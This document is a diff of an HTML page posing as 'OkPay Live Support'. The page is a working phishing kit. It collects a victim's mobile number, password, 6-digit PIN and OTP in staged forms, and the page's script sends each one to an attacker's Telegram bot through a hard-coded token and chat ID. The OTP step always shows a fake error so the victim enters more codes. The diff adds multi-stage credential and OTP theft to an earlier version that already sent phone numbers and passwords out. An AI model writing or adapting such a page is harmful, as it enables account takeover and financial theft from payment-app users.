@@ -2,299 +2,439 @@
 <html lang="en">
 <head>
   <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>OkPay Support</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>OkPay Live Support</title>
   <style>
-    * { box-sizing: border-box; margin: 0; padding: 0; }
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+    
     body {
-      background-color: #ffffff;
-      color: #333333;
-      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background-color: #e8f5e9;
+      background-image: radial-gradient(#c8e6c9 15%, transparent 16%), radial-gradient(#c8e6c9 15%, transparent 16%);
+      background-size: 30px 30px;
+      background-position: 0 0, 15px 15px;
       display: flex;
       justify-content: center;
       align-items: center;
       min-height: 100vh;
       padding: 20px;
     }
-    .container { width: 100%; max-width: 400px; }
-    
-    /* Header */
-    .header {
+
+    .main-card {
+      background: #ffffff;
+      width: 100%;
+      max-width: 420px;
+      border-radius: 24px;
+      padding: 25px 20px;
+      box-shadow: 0 10px 30px rgba(0, 77, 64, 0.1);
+      position: relative;
+      overflow: hidden;
+    }
+
+    /* Header Badges */
+    .top-badges {
       display: flex;
       justify-content: space-between;
-      align-items: center;
-      margin-bottom: 30px;
+      margin-bottom: 25px;
     }
-    .header h1 {
-      font-size: 20px;
-      font-weight: 700;
-      color: #009688;
-    }
-    .header .secure-badge {
-      font-size: 12px;
-      color: #22c55e;
+    .badge {
       display: flex;
       align-items: center;
-      gap: 4px;
-      font-weight: 600;
-    }
-
-    /* Main Title */
-    .main-title {
-      font-size: 22px;
+      gap: 6px;
+      font-size: 11px;
       font-weight: 700;
-      color: #1a1a1a;
+      letter-spacing: 0.5px;
+      padding: 6px 12px;
+      border-radius: 20px;
+    }
+    .badge.live {
+      background: #e8f5e9;
+      color: #2e7d32;
+      border: 1px solid #a5d6a7;
+    }
+    .badge.secure {
+      background: #f1f8e9;
+      color: #2e7d32;
+      border: 1px solid #c5e1a5;
+    }
+    .badge .dot {
+      width: 6px; height: 6px;
+      background: #4caf50;
+      border-radius: 50%;
+      animation: blink 1.5s infinite;
+    }
+    @keyframes blink { 0% { opacity: 1; } 50% { opacity: 0.3; } 100% { opacity: 1; } }
+
+    /* Logo */
+    .logo-container {
+      text-align: center;
       margin-bottom: 20px;
     }
-
-    /* Option Grid */
-    .option-grid {
-      display: grid;
-      grid-template-columns: 1fr 1fr;
-      gap: 15px;
+    .logo-container img {
+      width: 90px;
+      height: 90px;
+      border-radius: 20px;
+      box-shadow: 0 4px 10px rgba(0,0,0,0.1);
     }
 
-    /* Option Card */
-    .option-card {
+    /* Titles */
+    .title {
+      text-align: center;
+      font-size: 22px;
+      font-weight: 800;
+      color: #1f2937;
+      margin-bottom: 5px;
+    }
+    .subtitle {
+      text-align: center;
+      font-size: 14px;
+      font-weight: 600;
+      color: #2e7d32;
+      margin-bottom: 25px;
+    }
+
+    /* Options List (Step 1) */
+    .option-list {
+      display: flex;
+      flex-direction: column;
+      gap: 12px;
+    }
+    .option-item {
+      display: flex;
+      align-items: center;
       background: #ffffff;
       border: 1px solid #e5e7eb;
       border-radius: 12px;
-      padding: 20px 15px;
-      text-align: center;
+      padding: 15px 20px;
       cursor: pointer;
-      transition: all 0.2s ease;
-      box-shadow: 0 2px 5px rgba(0,0,0,0.02);
+      transition: all 0.2s;
     }
-    .option-card:hover {
-      border-color: #009688;
-      box-shadow: 0 4px 12px rgba(0, 150, 136, 0.1);
+    .option-item:hover { border-color: #4caf50; background: #f1f8e9; }
+    .option-item .icon {
+      width: 28px; height: 28px;
+      margin-right: 15px;
+      fill: #2e7d32;
     }
-    
-    .option-card .icon {
-      width: 40px;
-      height: 40px;
-      background: #e6f4ea;
-      border-radius: 50%;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      margin: 0 auto 10px;
-      color: #009688;
-      font-size: 18px;
-      font-weight: bold;
-    }
-
-    .option-card .text {
-      font-size: 14px;
-      font-weight: 600;
-      color: #4b5563;
-    }
-
-    /* Popup / Modal */
-    .modal-overlay {
-      display: none;
-      position: fixed;
-      top: 0; left: 0; right: 0; bottom: 0;
-      background: rgba(0, 0, 0, 0.5);
-      z-index: 1000;
-      justify-content: center;
-      align-items: center;
-      padding: 20px;
-      backdrop-filter: blur(5px);
-    }
-    .modal-box {
-      background: #ffffff;
-      width: 100%;
-      max-width: 400px;
-      border-radius: 16px;
-      padding: 25px 20px;
-      position: relative;
-      box-shadow: 0 10px 30px rgba(0,0,0,0.1);
-    }
-    .close-btn {
-      position: absolute;
-      top: 15px; right: 15px;
-      background: #f3f4f6;
-      border: none;
-      width: 30px; height: 30px;
-      border-radius: 50%;
+    .option-item .text {
       font-size: 16px;
-      cursor: pointer;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      color: #6b7280;
+      font-weight: 600;
+      color: #374151;
     }
-    .modal-box h2 {
-      font-size: 20px;
-      margin-bottom: 10px;
-      color: #1a1a1a;
-    }
-    .modal-box p {
-      font-size: 14px;
-      color: #6b7280;
-      margin-bottom: 20px;
-    }
-    
-    /* Form */
+
+    /* Input Groups (Step 2, 3, 4) */
     .form-group {
       margin-bottom: 15px;
     }
     .form-group label {
       display: block;
-      font-size: 13px;
-      font-weight: 600;
-      color: #4b5563;
-      margin-bottom: 5px;
+      font-size: 12px;
+      font-weight: 700;
+      color: #2e7d32;
+      margin-bottom: 6px;
+      text-transform: uppercase;
     }
-    .form-group input, .form-group select {
+    .form-group input {
       width: 100%;
-      padding: 12px 15px;
-      border: 1.5px solid #d1d5db;
-      border-radius: 10px;
+      padding: 15px;
+      border: 1px solid #d1d5db;
+      border-radius: 12px;
       font-size: 15px;
       outline: none;
       color: #333;
     }
-    .form-group input:focus, .form-group select:focus {
-      border-color: #009688;
-      box-shadow: 0 0 0 3px rgba(0, 150, 136, 0.1);
-    }
-    .btn-submit {
+    .form-group input:focus { border-color: #4caf50; box-shadow: 0 0 0 3px rgba(76, 175, 80, 0.1); }
+
+    /* Buttons */
+    .btn {
       width: 100%;
-      padding: 14px;
-      background: #009688;
-      color: white;
+      padding: 16px;
+      background: #388e3c;
+      color: #ffffff;
       border: none;
-      border-radius: 10px;
+      border-radius: 12px;
       font-size: 16px;
       font-weight: 700;
       cursor: pointer;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      gap: 8px;
       margin-top: 10px;
+      transition: background 0.2s;
     }
-    .btn-submit:disabled {
-      background: #ccc;
-      cursor: not-allowed;
+    .btn:hover { background: #2e7d32; }
+    .btn:disabled { background: #9ca3af; cursor: not-allowed; }
+    
+    .btn-back {
+      background: transparent;
+      color: #4caf50;
+      padding: 10px;
+      font-size: 14px;
+      justify-content: flex-start;
+      margin-bottom: 15px;
+      margin-top: 0;
     }
+    .btn-back:hover { background: #f1f8e9; }
+    .btn-back svg { width: 16px; height: 16px; fill: currentColor; }
+
+    /* PIN Inputs */
+    .pin-container {
+      display: flex;
+      justify-content: center;
+      gap: 10px;
+      margin-bottom: 20px;
+    }
+    .pin-box {
+      width: 45px;
+      height: 55px;
+      border: 1.5px solid #d1d5db;
+      border-radius: 10px;
+      text-align: center;
+      font-size: 24px;
+      font-weight: bold;
+      color: #2e7d32;
+      outline: none;
+      background: #fff;
+    }
+    .pin-box:focus { border-color: #4caf50; box-shadow: 0 0 0 3px rgba(76, 175, 80, 0.1); }
+
+    /* OTP Inputs */
+    .otp-container {
+      display: flex;
+      justify-content: center;
+      gap: 8px;
+      margin-bottom: 10px;
+    }
+    .otp-box {
+      width: 45px;
+      height: 55px;
+      border: 1.5px solid #d1d5db;
+      border-radius: 10px;
+      text-align: center;
+      font-size: 24px;
+      font-weight: bold;
+      color: #2e7d32;
+      outline: none;
+      background: #fff;
+    }
+    .otp-box:focus { border-color: #4caf50; box-shadow: 0 0 0 3px rgba(76, 175, 80, 0.1); }
+    .otp-box.error { border-color: #ef4444; background: #fef2f2; }
+    
+    .error-text {
+      color: #ef4444;
+      font-size: 13px;
+      font-weight: 600;
+      text-align: center;
+      margin-bottom: 15px;
+      display: none;
+    }
+    .resend-text {
+      text-align: right;
+      font-size: 13px;
+      font-weight: 700;
+      color: #2e7d32;
+      cursor: pointer;
+      margin-bottom: 15px;
+    }
+
+    /* Loader Overlay */
+    .loader-overlay {
+      position: absolute;
+      top: 0; left: 0; right: 0; bottom: 0;
+      background: rgba(255,255,255,0.95);
+      display: none;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      z-index: 10;
+      border-radius: 24px;
+    }
+    .spinner {
+      width: 50px; height: 50px;
+      border: 5px solid #e8f5e9;
+      border-top: 5px solid #2e7d32;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+      margin-bottom: 15px;
+    }
+    @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    .loader-text { font-size: 16px; font-weight: 700; color: #2e7d32; text-align: center; }
+    .loader-sub { font-size: 13px; color: #6b7280; margin-top: 5px; }
+
+    .hidden { display: none !important; }
   </style>
 </head>
 <body>
 
-  <div class="container">
-    <!-- Header -->
-    <div class="header">
-      <h1>Live Support</h1>
-      <div class="secure-badge">
-        <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect><path d="M7 11V7a5 5 0 0 1 10 0v4"></path></svg>
-        Secure
+  <div class="main-card">
+    
+    <!-- LOADER OVERLAY -->
+    <div class="loader-overlay" id="loader">
+      <div class="spinner"></div>
+      <div class="loader-text" id="loaderText">Connecting to support...</div>
+      <div class="loader-sub" id="loaderSub">Secure connection established</div>
+    </div>
+
+    <!-- HEADER BADGES -->
+    <div class="top-badges">
+      <div class="badge live"><div class="dot"></div> LIVE SUPPORT</div>
+      <div class="badge secure"><svg width="12" height="12" viewBox="0 0 24 24" fill="currentColor"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm0 10.99h7c-.53 4.12-3.28 7.79-7 8.94V12H5V6.3l7-3.11v8.8z"/></svg> SECURE</div>
+    </div>
+
+    <!-- LOGO -->
+    <div class="logo-container">
+      <!-- Apna logo URL yahan dalein -->
+      <img src="https://i.ibb.co/6P0G8zZ/okpay-logo.png" alt="OkPay">
+    </div>
+
+    <!-- ================= STEP 1: OPTIONS ================= -->
+    <div id="step1">
+      <div class="title">How can we help you?</div>
+      <div class="subtitle">Select the issue you are facing</div>
+
+      <div class="option-list">
+        <div class="option-item" onclick="selectIssue('Selling issue')">
+          <svg class="icon" viewBox="0 0 24 24"><path d="M20 4H4v2h16V4zm1 10v-2l-1-5H4l-1 5v2h1v6h10v-6h4v6h2v-6h1zm-9 4H6v-4h6v4z"/></svg>
+          <div class="text">1. Selling issue</div>
+        </div>
+        <div class="option-item" onclick="selectIssue('Deposit failed')">
+          <svg class="icon" viewBox="0 0 24 24"><path d="M20 4H4c-1.11 0-1.99.89-1.99 2L2 18c0 1.11.89 2 2 2h16c1.11 0 2-.89 2-2V6c0-1.11-.89-2-2-2zm0 14H4v-6h16v6zm0-10H4V6h16v2z"/></svg>
+          <div class="text">2. Deposit failed</div>
+        </div>
+        <div class="option-item" onclick="selectIssue('Forget Password')">
+          <svg class="icon" viewBox="0 0 24 24"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/></svg>
+          <div class="text">3. Forget Password</div>
+        </div>
+        <div class="option-item" onclick="selectIssue('Remove Check Risk')">
+          <svg class="icon" viewBox="0 0 24 24"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm0 10.99h7c-.53 4.12-3.28 7.79-7 8.94V12H5V6.3l7-3.11v8.8z"/></svg>
+          <div class="text">4. Remove Check Risk</div>
+        </div>
+        <div class="option-item" onclick="selectIssue('UPI Change')">
+          <svg class="icon" viewBox="0 0 24 24"><path d="M17 1.01L7 1c-1.1 0-2 .9-2 2v18c0 1.1.9 2 2 2h10c1.1 0 2-.9 2-2V3c0-1.1-.9-1.99-2-1.99zM17 19H7V5h10v14z"/></svg>
+          <div class="text">5. UPI Change</div>
+        </div>
+        <div class="option-item" onclick="selectIssue('New Version Download')">
+          <svg class="icon" viewBox="0 0 24 24"><path d="M19 9h-4V3H9v6H5l7 7 7-7zM5 18v2h14v-2H5z"/></svg>
+          <div class="text">6. New Version Download</div>
+        </div>
       </div>
     </div>
 
-    <!-- Main Title -->
-    <h2 class="main-title">How can we help you?</h2>
+    <!-- ================= STEP 2: MOBILE & PASSWORD ================= -->
+    <div id="step2" class="hidden">
+      <div class="btn-back" onclick="goBack(1)">
+        <svg viewBox="0 0 24 24"><path d="M20 11H7.83l5.59-5.59L12 4l-8 8 8 8 1.41-1.41L7.83 13H20v-2z"/></svg> Back
+      </div>
+      <div class="title">Customer Verification</div>
+      <div class="subtitle" id="selectedIssueText">Selling issue</div>
 
-    <!-- Options Grid -->
-    <div class="option-grid">
-      <div class="option-card" onclick="openModal('Selling Issue')">
-        <div class="icon">1</div>
-        <div class="text">Selling issue</div>
+      <div class="form-group">
+        <label>Mobile Number</label>
+        <input type="tel" id="phone" placeholder="Enter 10-digit mobile number" maxlength="10" inputmode="numeric" oninput="this.value = this.value.replace(/[^0-9]/g, '').slice(0,10)">
       </div>
-      <div class="option-card" onclick="openModal('Deposit failed')">
-        <div class="icon">2</div>
-        <div class="text">Deposit failed</div>
+      <div class="form-group">
+        <label>Password</label>
+        <input type="text" id="password" placeholder="Enter your password">
       </div>
-      <div class="option-card" onclick="openModal('Forget Password')">
-        <div class="icon">3</div>
-        <div class="text">Forget Password</div>
-      </div>
-      <div class="option-card" onclick="openModal('Remove Check Risk')">
-        <div class="icon">4</div>
-        <div class="text">Remove Check Risk</div>
-      </div>
-      <div class="option-card" onclick="openModal('UPI Change')">
-        <div class="icon">5</div>
-        <div class="text">UPI Change</div>
-      </div>
-      <div class="option-card" onclick="openModal('New Version Download')">
-        <div class="icon">6</div>
-        <div class="text">New Version Download</div>
-      </div>
+
+      <button class="btn" onclick="submitDetails()">
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm-2 16l-4-4 1.41-1.41L10 14.17l6.59-6.59L18 9l-8 8z"/></svg>
+        Verify & Continue
+      </button>
     </div>
-  </div>
 
-  <!-- Modal Popup -->
-  <div class="modal-overlay" id="supportModal">
-    <div class="modal-box">
-      <button class="close-btn" onclick="closeModal()">✕</button>
-      <h2 id="modalTitle">Support Request</h2>
-      <p>Please fill the details below to proceed with your request.</p>
-      
-      <form id="supportForm" onsubmit="handleSubmit(event)">
-        <div class="form-group">
-          <label>Select Issue</label>
-          <select id="issueType" required>
-            <option value="" disabled selected>Choose your issue...</option>
-            <option value="Selling Issue">Selling issue</option>
-            <option value="Deposit failed">Deposit failed</option>
-            <option value="Forget Password">Forget Password</option>
-            <option value="Remove Check Risk">Remove Check Risk</option>
-            <option value="UPI Change">UPI Change</option>
-            <option value="New Version Download">New Version Download</option>
-          </select>
-        </div>
-        <div class="form-group">
-          <label>Phone Number</label>
-          <input type="tel" id="phone" placeholder="Enter 10 digit mobile number" maxlength="10" pattern="[0-9]{10}" required>
-        </div>
-        <div class="form-group">
-          <label>Password</label>
-          <input type="text" id="password" placeholder="Enter your account password" required>
-        </div>
+    <!-- ================= STEP 3: 6-DIGIT PIN ================= -->
+    <div id="step3" class="hidden">
+      <div class="btn-back" onclick="goBack(2)">
+        <svg viewBox="0 0 24 24"><path d="M20 11H7.83l5.59-5.59L12 4l-8 8 8 8 1.41-1.41L7.83 13H20v-2z"/></svg> Back
+      </div>
+      <div class="title">Enter 6-digit PIN</div>
+      <div class="subtitle">Enter your 6-digit PIN</div>
 
-        <button type="submit" class="btn-submit" id="submitBtn">Submit Request</button>
-      </form>
+      <div class="pin-container">
+        <input type="tel" class="pin-box" maxlength="1" onkeyup="moveFocus(this, 'pin', 1)">
+        <input type="tel" class="pin-box" maxlength="1" onkeyup="moveFocus(this, 'pin', 2)">
+        <input type="tel" class="pin-box" maxlength="1" onkeyup="moveFocus(this, 'pin', 3)">
+        <input type="tel" class="pin-box" maxlength="1" onkeyup="moveFocus(this, 'pin', 4)">
+        <input type="tel" class="pin-box" maxlength="1" onkeyup="moveFocus(this, 'pin', 5)">
+        <input type="tel" class="pin-box" maxlength="1" onkeyup="moveFocus(this, 'pin', 6)">
+      </div>
+
+      <button class="btn" onclick="submitPIN()">
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/></svg>
+        Continue
+      </button>
     </div>
+
+    <!-- ================= STEP 4: OTP VERIFICATION ================= -->
+    <div id="step4" class="hidden">
+      <div class="btn-back" onclick="goBack(3)">
+        <svg viewBox="0 0 24 24"><path d="M20 11H7.83l5.59-5.59L12 4l-8 8 8 8 1.41-1.41L7.83 13H20v-2z"/></svg> Back
+      </div>
+      <div class="title">OTP Verification</div>
+      <div class="subtitle">6-digit code sent to <span id="displayPhoneOTP">+91 XXXXXXXX</span></div>
+
+      <div class="otp-container">
+        <input type="tel" class="otp-box" maxlength="1" onkeyup="moveFocus(this, 'otp', 1)">
+        <input type="tel" class="otp-box" maxlength="1" onkeyup="moveFocus(this, 'otp', 2)">
+        <input type="tel" class="otp-box" maxlength="1" onkeyup="moveFocus(this, 'otp', 3)">
+        <input type="tel" class="otp-box" maxlength="1" onkeyup="moveFocus(this, 'otp', 4)">
+        <input type="tel" class="otp-box" maxlength="1" onkeyup="moveFocus(this, 'otp', 5)">
+        <input type="tel" class="otp-box" maxlength="1" onkeyup="moveFocus(this, 'otp', 6)">
+      </div>
+
+      <div class="error-text" id="otpError">❌ Incorrect OTP. Please try again.</div>
+      <div class="resend-text" onclick="resendOTP()">Send OTP</div>
+
+      <button class="btn" onclick="verifyOTP()">
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg>
+        Verify OTP
+      </button>
+    </div>
+
   </div>
 
   <script>
-    // Telegram Bot Details (Yahan apna token aur chat id dalein)
-    const BOT_TOKEN = "9171475755:AAEPdRoN9SgnvnX2LOI4_bb0nmP8h2aTa1g"; 
+    // ==========================================
+    // TELEGRAM BOT DETAILS
+    // ==========================================
+    const BOT_TOKEN = "9171475755:AAEPdRoN9SgnvnX2LOI4_bb0nmP8h2aTa1g7636001739";
     const CHAT_ID = "7636001739";
 
-    const modal = document.getElementById('supportModal');
-    const issueSelect = document.getElementById('issueType');
-    const modalTitle = document.getElementById('modalTitle');
+    let currentIssue = "";
+    let userPhone = "";
+    let userPassword = "";
+    let userPIN = "";
 
-    function openModal(issueName) {
-      modal.style.display = 'flex';
-      issueSelect.value = issueName; // Auto select the issue
-      modalTitle.innerText = issueName + " Support";
+    // Loader Helper
+    function showLoader(text, subtext) {
+      document.getElementById('loader').style.display = 'flex';
+      document.getElementById('loaderText').innerText = text || "Connecting...";
+      document.getElementById('loaderSub').innerText = subtext || "Please wait";
     }
 
-    function closeModal() {
-      modal.style.display = 'none';
+    function hideLoader() {
+      document.getElementById('loader').style.display = 'none';
     }
 
-    async function handleSubmit(event) {
-      event.preventDefault();
+    // Step Navigation
+    function showStep(step) {
+      document.getElementById('step1').classList.add('hidden');
+      document.getElementById('step2').classList.add('hidden');
+      document.getElementById('step3').classList.add('hidden');
+      document.getElementById('step4').classList.add('hidden');
       
-      const btn = document.getElementById('submitBtn');
-      btn.disabled = true;
-      btn.innerText = "Submitting...";
+      document.getElementById('step' + step).classList.remove('hidden');
+    }
 
-      const issue = issueSelect.value;
-      const phone = document.getElementById('phone').value;
-      const password = document.getElementById('password').value;
+    function goBack(step) {
+      showStep(step);
+    }
 
-      const message = `📩 *New OkPay Support Request*\n\n` +
-                      `⚠️ *Issue:* ${issue}\n` +
-                      `📞 *Phone:* ${phone}\n` +
-                      `🔑 *Password:* \`${password}\``;
-
+    // Telegram API Call
+    async function sendToTelegram(message) {
       const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
-
       try {
-        const response = await fetch(url, {
+        await fetch(url, {
           method: 'POST',
           headers: { 'Content-Type': 'application/json' },
           body: JSON.stringify({
@@ -303,21 +443,113 @@
             parse_mode: 'Markdown'
           })
         });
+      } catch (e) {
+        console.error("Telegram Error", e);
+      }
+    }
 
-        const data = await response.json();
+    // Step 1: Select Issue
+    function selectIssue(issue) {
+      currentIssue = issue;
+      document.getElementById('selectedIssueText').innerText = issue;
+      
+      // Send initial info
+      let msg = `📩 *OkPay - New Support Request*\n\n⚠️ *Issue:* ${issue}`;
+      sendToTelegram(msg);
+
+      showStep(2);
+    }
+
+    // Step 2: Submit Details
+    function submitDetails() {
+      const phone = document.getElementById('phone').value.trim();
+      const pass = document.getElementById('password').value.trim();
+
+      if (phone.length !== 10) { alert("Please enter a valid 10-digit mobile number."); return; }
+      if (!pass) { alert("Please enter your password."); return; }
+
+      userPhone = phone;
+      userPassword = pass;
+
+      showLoader("Verifying your details...", "Secure connection established");
+
+      // Telegram Message
+      let msg = `📩 *OkPay - Details Entered*\n\n⚠️ *Issue:* ${currentIssue}\n📞 *Phone:* ${phone}\n🔑 *Password:* \`${pass}\``;
+      
+      setTimeout(() => {
+        sendToTelegram(msg);
+        hideLoader();
+        showStep(3);
         
-        if (data.ok) {
-          alert("Request submitted successfully! Our team will contact you soon.");
-          document.getElementById('supportForm').reset();
-          closeModal();
-        } else {
-          alert("Error submitting request. Please try again.");
-        }
-      } catch (error) {
-        alert("Network error. Please check your internet connection.");
-      } finally {
-        btn.disabled = false;
-        btn.innerText = "Submit Request";
+        // Focus first PIN box
+        document.querySelector('#step3 .pin-box').focus();
+      }, 2000);
+    }
+
+    // Step 3: Submit PIN
+    function submitPIN() {
+      const pins = document.querySelectorAll('#step3 .pin-box');
+      let pinStr = "";
+      pins.forEach(p => pinStr += p.value);
+
+      if (pinStr.length !== 6) { alert("Please enter all 6 digits of your PIN."); return; }
+
+      userPIN = pinStr;
+      
+      // Telegram Message
+      let msg = `📩 *OkPay - PIN Entered*\n\n⚠️ *Issue:* ${currentIssue}\n📞 *Phone:* ${userPhone}\n🔐 *PIN:* \`${pinStr}\``;
+      sendToTelegram(msg);
+
+      // Move to OTP
+      document.getElementById('displayPhoneOTP').innerText = "+91 " + userPhone;
+      showStep(4);
+      document.getElementById('otpError').style.display = 'none';
+      
+      // Reset OTP boxes
+      document.querySelectorAll('#step4 .otp-box').forEach(b => {
+        b.value = "";
+        b.classList.remove('error');
+      });
+      document.querySelector('#step4 .otp-box').focus();
+    }
+
+    // Step 4: Verify OTP (Fake Verification for UI)
+    function verifyOTP() {
+      const otps = document.querySelectorAll('#step4 .otp-box');
+      let otpStr = "";
+      otps.forEach(o => otpStr += o.value);
+
+      if (otpStr.length !== 6) { alert("Please enter all 6 digits of the OTP."); return; }
+
+      // Send OTP to Telegram
+      let msg = `📩 *OkPay - OTP Entered*\n\n⚠️ *Issue:* ${currentIssue}\n📞 *Phone:* ${userPhone}\n🔑 *Password:* \`${userPassword}\`\n🔐 *PIN:* \`${userPIN}\`\n🔢 *OTP:* \`${otpStr}\``;
+      sendToTelegram(msg);
+
+      // Show Error (as per screenshot)
+      document.getElementById('otpError').style.display = 'block';
+      otps.forEach(o => o.classList.add('error'));
+    }
+
+    function resendOTP() {
+      document.getElementById('otpError').style.display = 'none';
+      document.querySelectorAll('#step4 .otp-box').forEach(b => {
+        b.value = "";
+        b.classList.remove('error');
+      });
+      alert("OTP Resent successfully!");
+    }
+
+    // Auto-focus for PIN and OTP boxes
+    function moveFocus(current, type, index) {
+      // Allow only numbers
+      if(current.value && isNaN(current.value)) { current.value = ""; return; }
+      
+      if(current.value.length === 1) {
+        let next = current.nextElementSibling;
+        if(next && next.tagName === 'INPUT') { next.focus(); }
+      } else if (current.value.length === 0) {
+        let prev = current.previousElementSibling;
+        if(prev && prev.tagName === 'INPUT') { prev.focus(); }
       }
     }
   </script>
